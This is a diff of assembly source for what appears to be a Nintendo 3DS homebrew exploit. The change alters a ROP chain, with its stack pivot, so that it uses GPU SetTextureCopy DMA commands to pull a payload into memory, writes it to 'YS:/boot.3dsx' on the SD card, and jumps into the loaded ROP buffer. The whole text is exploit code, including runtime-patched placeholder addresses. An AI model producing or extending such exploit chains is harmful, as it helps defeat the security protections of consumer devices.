@@ -33,17 +33,54 @@ MENU_OBJECT_LOC equ 0xBABE0000 ; for relocation
 			.word ROP_MENU_STACK_PIVOT ; stack pivot ; also r5 (garbage)
 	rop:
 		sleep 100*1000000,0
-		mount_sdmc ROP_MENU_MNT
-		fopen MENU_LOADEDROP_BUFADR-0x100,ROP_MENU_FNAME,1 
-		fread MENU_LOADEDROP_BUFADR-0x100,MENU_LOADEDROP_BUFADR-0xE0, MENU_LOADEDROP_BUFADR,0x10110
-		;gsp_acquire_right
-		;send_gx_cmd MENU_OBJECT_LOC + gxCommandGetRopbin - object
-		;sleep 10*1000*1000, 0x00000000
-		;gsp_release_right
+
+        ;mount_sdmc ROP_MENU_MNT
+		;fopen MENU_LOADEDROP_BUFADR-0x100,ROP_MENU_FNAME,1
+		;fread MENU_LOADEDROP_BUFADR-0x100,MENU_LOADEDROP_BUFADR-0xE0, MENU_LOADEDROP_BUFADR,0x10110
+
+		gsp_acquire_right
+        send_gx_cmd MENU_OBJECT_LOC + gxCommandGetRopbinFor3dsx - object
+		sleep 10*1000*1000, 0x00000000
+        gsp_release_right
+
+        
+
+        mount_sdmc ROP_MENU_MNT
+        fopen MENU_LOADEDROP_BUFADR-0x100, MENU_OBJECT_LOC + payload_boot3dsx_filename - object, 0x6
+		fseek MENU_LOADEDROP_BUFADR-0x100, 0, 0
+		fwrite MENU_LOADEDROP_BUFADR-0x100, MENU_LOADEDROP_BUFADR-0xE0, MENU_LOADEDROP_BUFADR , BOOT3DSX_SIZE, 0x1
+		fclose MENU_LOADEDROP_BUFADR-0x100
+
+        gsp_acquire_right
+        send_gx_cmd MENU_OBJECT_LOC + gxCommandGetRopbin - object
+		sleep 10*1000*1000, 0x00000000
+        gsp_release_right
+
 		jump_sp MENU_LOADEDROP_BUFADR ; sp
+    
+    payload_boot3dsx_filename:
+		; "YS:/boot.3dsx" in UTF-16LE
+		.halfword 0x0059, 0x0053, 0x003A, 0x002F, 0x0062, 0x006F, 0x006F, 0x0074, 0x002E, 0x0033, 0x0064, 0x0073, 0x0078, 0x0000
+	.align 0x4
 
 	gxCommandGetRopbin:
-	; .fill ((object + 0x60) - .), 0x0
+		.word 0x01000004 ; command header (SetTextureCopy)
+		.word 0xFADE0001 ; source address (patched by cn_initial)
+		.word MENU_LOADEDROP_BUFADR ; destination address
+		.word 0xFADE0002 ; size (patched by cn_initial)
+		.word 0x00000000 ; dim in
+		.word 0x00000000 ; dim out
+		.word 0x00000008 ; flags
+		.word 0x00000000 ; unused
+    gxCommandGetRopbinFor3dsx:
+		.word 0x01000004 ; command header (SetTextureCopy)
+		.word 0xFADE0003 ; source address (patched by cn_initial)
+		.word MENU_LOADEDROP_BUFADR ; destination address
+		.word BOOT3DSX_SIZE ; size (patched by cn_initial)
+		.word 0x00000000 ; dim in
+		.word 0x00000000 ; dim out
+		.word 0x00000008 ; flags
+		.word 0x00000000 ; unused
 	rop_offset:
 		.word rop - object
 
